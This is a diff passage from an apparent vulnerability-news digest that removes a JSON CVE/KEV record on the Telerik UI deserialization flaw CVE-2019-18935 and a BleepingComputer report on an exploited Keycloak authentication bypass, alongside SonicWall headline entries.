\u00a0archer\u00a0ax21\u00a0 Command injection vulnerability in firmware", "sources": [ { "db": "JVNDB", "id": "JVNDB-2023-005522" } ], "trust": 0.8 }, "type": { "@context": { "@vocab": "https://www.variotdbs.pl/ref/type#", "sources": { "@container": "@list", "@context": { "@vocab": "https://www.variotdbs.pl/ref/sources#" } } }, "data": "command injection", "sources": [ { "db": "CNNVD", "id": "CNNVD-202303-1280" } ], "trust": 0.6 } }
-
-### [(SiberKapan) CVE-2019-18935 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2019-18935)
-2026-12-21 · CIRCL KEV (exploited CVEs)
-Evidence: first-party · single source · full text
-
-> 1", "vulnerability-lookup:meta": { "cisa_known_exploited": { "cveID": "CVE-2019-18935", "cwes": ( "CWE-502" ), "dateAdded": "2021-11-03", "dueDate": "2022-05-03",...
-
-{ "containers": { "adp": [ { "providerMetadata": { "dateUpdated": "2024-08-05T02:02:40.029Z", "orgId": "af854a3a-2127-422b-91ae-364da2661108", "shortName": "CVE" }, "references": [ { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/whats-new/release-history" }, { "tags": [ "x_transferred" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "tags": [ "x_transferred" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "tags": [ "x_transferred" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "tags": [ "x_transferred" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "tags": [ "x_transferred" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" } ], "title": "CVE Program Container" }, { "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2019-18935", "options": [ { "Exploitation": "active" }, { "Automatable": "yes" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2025-02-04T20:02:54.779183Z", "version": "2.0.3" }, "type": "ssvc" } }, { "other": { "content": { "dateAdded": "2021-11-03", "reference": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2019-18935" }, "type": "kev" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-502", "description": "CWE-502 Deserialization of Untrusted Data", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2025-10-21T23:35:56.289Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "references": [ { "tags": [ "government-resource" ], "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2019-18935" } ], "timeline": [ { "lang": "en", "time": "2021-11-03T00:00:00.000Z", "value": "CVE-2019-18935 added to CISA KEV" } ], "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "n/a", "vendor": "n/a", "versions": [ { "status": "affected", "version": "n/a" } ] } ], "descriptions": [ { "lang": "en", "value": "Progress Telerik UI for ASP.NET AJAX through 2019.3.1023 contains a .NET deserialization vulnerability in the RadAsyncUpload function. This is exploitable when the encryption keys are known due to the presence of CVE-2017-11317 or CVE-2017-11357, or other means. Exploitation can result in remote code execution. (As of 2020.1.114, a default setting prevents the exploit. In 2019.3.1023, but not earlier versions, a non-default setting can prevent exploitation.)" } ], "problemTypes": [ { "descriptions": [ { "description": "n/a", "lang": "en", "type": "text" } ] } ], "providerMetadata": { "dateUpdated": "2023-03-15T00:00:00.000Z", "orgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "shortName": "mitre" }, "references": [ { "url": "https://www.telerik.com/support/whats-new/release-history" }, { "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "url": "https://github.com/bao7uo/RAU_crypto" }, { "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "url": "https://github.com/noperator/CVE-2019-18935" }, { "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" } ] } }, "cveMetadata": { "assignerOrgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "assignerShortName": "mitre", "cveId": "CVE-2019-18935", "datePublished": "2019-12-11T00:00:00.000Z", "dateReserved": "2019-11-13T00:00:00.000Z", "dateUpdated": "2025-10-21T23:35:56.289Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.1", "vulnerability-lookup:meta": { "cisa_known_exploited": { "cveID": "CVE-2019-18935", "cwes": [ "CWE-502" ], "dateAdded": "2021-11-03", "dueDate": "2022-05-03", "forensicTriage": "No", "knownRansomwareCampaignUse": "Known", "notes": "https://nvd.nist.gov/vuln/detail/CVE-2019-18935", "product": "Telerik UI for ASP.NET AJAX", "requiredAction": "Apply updates per vendor instructions.", "shortDescription": "Progress Telerik UI for ASP.NET AJAX contains a deserialization of untrusted data vulnerability through RadAsyncUpload which leads to code execution on the server in the context of the w3wp.exe process.", "vendorProject": "Progress", "vulnerabilityName": "Progress Telerik UI for ASP.NET AJAX Deserialization of Untrusted Data Vulnerability" }, "epss": { "cve": "CVE-2019-18935", "date": "2026-12-17", "epss": "0.99737", "percentile": "0.99953" }, "fkie_nvd": { "cisaActionDue": "2022-05-03", "cisaExploitAdd": "2021-11-03", "cisaRequiredAction": "Apply updates per vendor instructions.", "cisaVulnerabilityName": "Progress Telerik UI for ASP.NET AJAX Deserialization of Untrusted Data Vulnerability", "configurations": [ { "nodes": [ { "cpeMatch": [ { "criteria": "cpe:2.3:a:telerik:ui_for_asp.net_ajax:*:*:*:*:*:*:*:*", "matchCriteriaId": "4830E2C4-2481-466D-B46F-8562D226CC41", "versionEndIncluding": "2020.1.114", "versionStartIncluding": "2011.1.315", "vulnerable": true } ], "negate": false, "operator": "OR" } ] } ], "descriptions": [ { "lang": "en", "value": "Progress Telerik UI for ASP.NET AJAX through 2019.3.1023 contains a .NET deserialization vulnerability in the RadAsyncUpload function. This is exploitable when the encryption keys are known due to the presence of CVE-2017-11317 or CVE-2017-11357, or other means. Exploitation can result in remote code execution. (As of 2020.1.114, a default setting prevents the exploit. In 2019.3.1023, but not earlier versions, a non-default setting can prevent exploitation.)" }, { "lang": "es", "value": "Progress Telerik UI para ASP.NET AJAX hasta 2019.3.1023 contiene una vulnerabilidad de deserializaci\u00f3n de .NET en la funci\u00f3n RadAsyncUpload. Esto es explotable cuando las claves de cifrado se conocen debido a la presencia de CVE-2017-11317 o CVE-2017-11357, u otros medios. La explotaci\u00f3n puede resultar en la ejecuci\u00f3n remota de c\u00f3digo. (A partir de 2020.1.114, una configuraci\u00f3n predeterminada evita la explotaci\u00f3n. En 2019.3.1023, pero no en versiones anteriores, una configuraci\u00f3n no predeterminada puede evitar la explotaci\u00f3n)." } ], "id": "CVE-2019-18935", "lastModified": "2024-11-21T04:33:52.257", "metrics": { "cvssMetricV2": [ { "acInsufInfo": false, "baseSeverity": "HIGH", "cvssData": { "accessComplexity": "LOW", "accessVector": "NETWORK", "authentication": "NONE", "availabilityImpact": "PARTIAL", "baseScore": 7.5, "confidentialityImpact": "PARTIAL", "integrityImpact": "PARTIAL", "vectorString": "AV:N/AC:L/Au:N/C:P/I:P/A:P", "version": "2.0" }, "exploitabilityScore": 10.0, "impactScore": 6.4, "obtainAllPrivilege": false, "obtainOtherPrivilege": false, "obtainUserPrivilege": false, "source": "nvd@nist.gov", "type": "Primary", "userInteractionRequired": false } ], "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "nvd@nist.gov", "type": "Primary" } ] }, "published": "2019-12-11T13:15:11.767", "references": [ { "source": "cve@mitre.org", "tags": [ "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "source": "cve@mitre.org", "tags": [ "Not Applicable" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "source": "cve@mitre.org", "tags": [ "Press/Media Coverage" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" }, { "source": "cve@mitre.org", "tags": [ "Patch", "Vendor Advisory" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "source": "cve@mitre.org", "tags": [ "Release Notes" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "source": "cve@mitre.org", "tags": [ "Release Notes", "Vendor Advisory" ], "url": "https://www.telerik.com/support/whats-new/release-history" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Not Applicable" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Press/Media Coverage" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Patch", "Vendor Advisory" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes", "Vendor Advisory" ], "url": "https://www.telerik.com/support/whats-new/release-history" } ], "sourceIdentifier": "cve@mitre.org", "vulnStatus": "Modified", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-502" } ], "source": "nvd@nist.gov", "type": "Primary" } ] }, "nvd": { "cve": { "cisaActionDue": "2022-05-03", "cisaExploitAdd": "2021-11-03", "cisaRequiredAction": "Apply updates per vendor instructions.", "cisaVulnerabilityName": "Progress Telerik UI for ASP.NET AJAX Deserialization of Untrusted Data Vulnerability", "configurations": [ { "nodes": [ { "cpeMatch": [ { "criteria": "cpe:2.3:a:telerik:ui_for_asp.net_ajax:*:*:*:*:*:*:*:*", "matchCriteriaId": "4830E2C4-2481-466D-B46F-8562D226CC41", "versionEndIncluding": "2020.1.114", "versionStartIncluding": "2011.1.315", "vulnerable": true } ], "negate": false, "operator": "OR" } ] } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Progress Telerik UI for ASP.NET AJAX through 2019.3.1023 contains a .NET deserialization vulnerability in the RadAsyncUpload function. This is exploitable when the encryption keys are known due to the presence of CVE-2017-11317 or CVE-2017-11357, or other means. Exploitation can result in remote code execution. (As of 2020.1.114, a default setting prevents the exploit. In 2019.3.1023, but not earlier versions, a non-default setting can prevent exploitation.)" }, { "lang": "es", "value": "Progress Telerik UI para ASP.NET AJAX hasta 2019.3.1023 contiene una vulnerabilidad de deserializaci\u00f3n de .NET en la funci\u00f3n RadAsyncUpload. Esto es explotable cuando las claves de cifrado se conocen debido a la presencia de CVE-2017-11317 o CVE-2017-11357, u otros medios. La explotaci\u00f3n puede resultar en la ejecuci\u00f3n remota de c\u00f3digo. (A partir de 2020.1.114, una configuraci\u00f3n predeterminada evita la explotaci\u00f3n. En 2019.3.1023, pero no en versiones anteriores, una configuraci\u00f3n no predeterminada puede evitar la explotaci\u00f3n)." } ], "id": "CVE-2019-18935", "lastModified": "2025-11-07T19:37:21.263", "metrics": { "cvssMetricV2": [ { "acInsufInfo": false, "baseSeverity": "HIGH", "cvssData": { "accessComplexity": "LOW", "accessVector": "NETWORK", "authentication": "NONE", "availabilityImpact": "PARTIAL", "baseScore": 7.5, "confidentialityImpact": "PARTIAL", "integrityImpact": "PARTIAL", "vectorString": "AV:N/AC:L/Au:N/C:P/I:P/A:P", "version": "2.0" }, "exploitabilityScore": 10.0, "impactScore": 6.4, "obtainAllPrivilege": false, "obtainOtherPrivilege": false, "obtainUserPrivilege": false, "source": "nvd@nist.gov", "type": "Primary", "userInteractionRequired": false } ], "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "nvd@nist.gov", "type": "Primary" }, { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ] }, "published": "2019-12-11T13:15:11.767", "references": [ { "source": "cve@mitre.org", "tags": [ "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "source": "cve@mitre.org", "tags": [ "Not Applicable" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "source": "cve@mitre.org", "tags": [ "Press/Media Coverage" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" }, { "source": "cve@mitre.org", "tags": [ "Patch", "Vendor Advisory" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "source": "cve@mitre.org", "tags": [ "Release Notes" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "source": "cve@mitre.org", "tags": [ "Release Notes", "Vendor Advisory" ], "url": "https://www.telerik.com/support/whats-new/release-history" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory", "VDB Entry" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Not Applicable" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Press/Media Coverage" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Patch", "Vendor Advisory" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes", "Vendor Advisory" ], "url": "https://www.telerik.com/support/whats-new/release-history" }, { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "tags": [ "US Government Resource" ], "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2019-18935" } ], "sourceIdentifier": "cve@mitre.org", "vulnStatus": "Analyzed", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-502" } ], "source": "nvd@nist.gov", "type": "Primary" }, { "description": [ { "lang": "en", "value": "CWE-502" } ], "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "providerMetadata": { "dateUpdated": "2024-08-05T02:02:40.029Z", "orgId": "af854a3a-2127-422b-91ae-364da2661108", "shortName": "CVE" }, "references": [ { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/whats-new/release-history" }, { "tags": [ "x_transferred" ], "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "tags": [ "x_transferred" ], "url": "https://github.com/bao7uo/RAU_crypto" }, { "tags": [ "x_transferred" ], "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "tags": [ "x_transferred" ], "url": "https://github.com/noperator/CVE-2019-18935" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "tags": [ "x_transferred" ], "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "tags": [ "x_transferred" ], "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" } ], "title": "CVE Program Container" }, { "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2019-18935", "options": [ { "Exploitation": "active" }, { "Automatable": "yes" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2025-02-04T20:02:54.779183Z", "version": "2.0.3" }, "type": "ssvc" } }, { "other": { "content": { "dateAdded": "2021-11-03", "reference": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2019-18935" }, "type": "kev" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-502", "description": "CWE-502 Deserialization of Untrusted Data", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2025-02-04T20:02:37.712Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "references": [ { "tags": [ "government-resource" ], "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2019-18935" } ], "timeline": [ { "lang": "en", "time": "2021-11-03T00:00:00.000Z", "value": "CVE-2019-18935 added to CISA KEV" } ], "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "n/a", "vendor": "n/a", "versions": [ { "status": "affected", "version": "n/a" } ] } ], "descriptions": [ { "lang": "en", "value": "Progress Telerik UI for ASP.NET AJAX through 2019.3.1023 contains a .NET deserialization vulnerability in the RadAsyncUpload function. This is exploitable when the encryption keys are known due to the presence of CVE-2017-11317 or CVE-2017-11357, or other means. Exploitation can result in remote code execution. (As of 2020.1.114, a default setting prevents the exploit. In 2019.3.1023, but not earlier versions, a non-default setting can prevent exploitation.)" } ], "problemTypes": [ { "descriptions": [ { "description": "n/a", "lang": "en", "type": "text" } ] } ], "providerMetadata": { "dateUpdated": "2023-03-15T00:00:00.000Z", "orgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "shortName": "mitre" }, "references": [ { "url": "https://www.telerik.com/support/whats-new/release-history" }, { "url": "https://codewhitesec.blogspot.com/2019/02/telerik-revisited.html" }, { "url": "https://www.telerik.com/support/kb/aspnet-ajax/details/allows-javascriptserializer-deserialization" }, { "url": "https://github.com/bao7uo/RAU_crypto" }, { "url": "https://know.bishopfox.com/research/cve-2019-18935-remote-code-execution-in-telerik-ui" }, { "url": "https://github.com/noperator/CVE-2019-18935" }, { "url": "http://packetstormsecurity.com/files/155720/Telerik-UI-Remote-Code-Execution.html" }, { "url": "https://www.telerik.com/support/whats-new/aspnet-ajax/release-history/ui-for-asp-net-ajax-r1-2020-%28version-2020-1-114%29" }, { "url": "http://packetstormsecurity.com/files/159653/Telerik-UI-ASP.NET-AJAX-RadAsyncUpload-Deserialization.html" }, { "url": "https://www.bleepingcomputer.com/news/security/us-federal-agency-hacked-using-old-telerik-bug-to-steal-data/" } ] } }, "cveMetadata": { "assignerOrgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "assignerShortName": "mitre", "cveId": "CVE-2019-18935", "datePublished": "2019-12-11T00:00:00.000Z", "dateReserved": "2019-11-13T00:00:00.000Z", "dateUpdated": "2025-10-21T23:35:56.289Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.1" } } }
-
-### [Critical Keycloak flaw reportedly exploited to hijack accounts](https://www.bleepingcomputer.com/news/security/critical-keycloak-flaw-reportedly-exploited-to-hijack-accounts/)
-2026-12-20 · Bleeping Computer
-Evidence: press · single source · full text
-
-> A critical Keycloak authentication bypass vulnerability is reportedly being exploited in attacks, allowing threat actors to take over user accounts, including administrators'...
-
-A critical Keycloak authentication bypass vulnerability is reportedly being exploited in attacks, allowing threat actors to take over user accounts, including administrators' accounts, without knowing their passwords or completing multi-factor authentication (MFA).
-
-Keycloak is an open-source identity and access management (IAM) platform that provides centralized authentication, single sign-on (SSO), and user management for applications and services.
-
-The application also lets users sign in with accounts from other services, such as Google, GitHub, and Microsoft Entra ID, through a feature known as identity brokering.
-
-The vulnerability, tracked as CVE-2026-127227 and assigned a critical severity score of 9.6, was reported to Red Hat on November 12. It was publicly disclosed on December 15, when security updates were released.
-
-The vulnerability is caused by how Keycloak handles logins through external identity providers.
-
-When a user signs in successfully, Keycloak records that authentication was completed but fails to track which user was authenticated.
-
-This allows attackers to sign in using their own accounts and then trick Keycloak into logging them in as another user, including an administrator.
-
-Exploiting the vulnerability does not require the targeted user to interact with the attacker, nor does it require the attacker to know the victim's password or have access to their MFA device.
-
-While attackers need a valid account with an external identity provider configured in Keycloak, these can be easy to obtain in setups that allow users to log in using publicly available identity providers or offer self-service registration.
-
-A proof-of-concept (PoC) exploit has already been publicly released that demonstrates an account takeover, while a separate exploitation guide notes that differences in authentication workflows, identity providers, account linking, and custom authentication settings make reliable automated exploitation across deployments more challenging.
-
-Because Keycloak provides centralized authentication, compromising an account could let attackers access multiple connected applications and services with the victim's privileges.
-
-Compromising a realm administrator could have significantly more consequences, potentially allowing attackers to modify authentication settings, manage users, and change access permissions within the affected realm.
-
-On December 17, a post on Y Combinator's Hacker News claimed that the vulnerability was being actively exploited but provided no evidence of attacks. The post's title was subsequently changed to remove the claim of active exploitation.
-
-BleepingComputer has since learned that incident responders are investigating cyberattacks where the Keycloak vulnerability is suspected to have provided initial access.
-
-However, limitations in Keycloak's logging have made it difficult for investigators to conclusively determine whether the flaw was used to breach the organizations.
-
-On December 17, the Computer Emergency Response Team for the European Union (CERT-EU) issued an advisory warning that the flaw affects deployments using external identity brokering, including Red Hat builds of Keycloak 26.4 and 26.6 and Red Hat Single Sign-On 7.6.
-
-The flaw is fixed in upstream Keycloak 26.8.3, although the full range of affected upstream versions has not been established.
-
-Given the release of a public exploit code and reports of suspected attacks, administrators should install the security updates as soon as possible.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-CISA warns of Microsoft Azure vulnerability exploited in attacks
-
-Critical 21-year-old Linux flaw lets hackers bypass IPv6 firewall rules
-
-CISA: SonicWall SMA1000 flaws now exploited by ransomware gangs
-
-PHP fixes two critical RCE flaws in Apache mod_php
-
-Hackers exploit critical FortiWeb flaw to create rogue admin accounts
 
 ### [SonicWall Products Multiple Vulnerabilities](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNamt6ZU8tbGF0Zm9iN0d6b1djZkFFYng4RTB3NUVRWUwyOUlxMmxzMVZycERqT29uRnh4SkJYUl9zSHQtcjNLa2dEVDVpX3hFTUZxOHFkcnAwYkp3TzdURldLZmVONUgzbzd1RUFCeEJ3S2dodmNwTTVuM1FXd2MzcU5Cc1ZwVVRkSmZySDhxUEU1OGdMcmp3djlIcGhqWGlkV2ZGMFVYVkNEbHlKaXBydUhhLVdvaktjZlFEV1RvZHRHSVk?oc=5)
 2026-12-21 · Google News: SonicWall · SonicWall
@@ -2827,6 +3011,10 @@ Evidence: aggregator · 3 sources · no text
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · 3 sources · no text
 
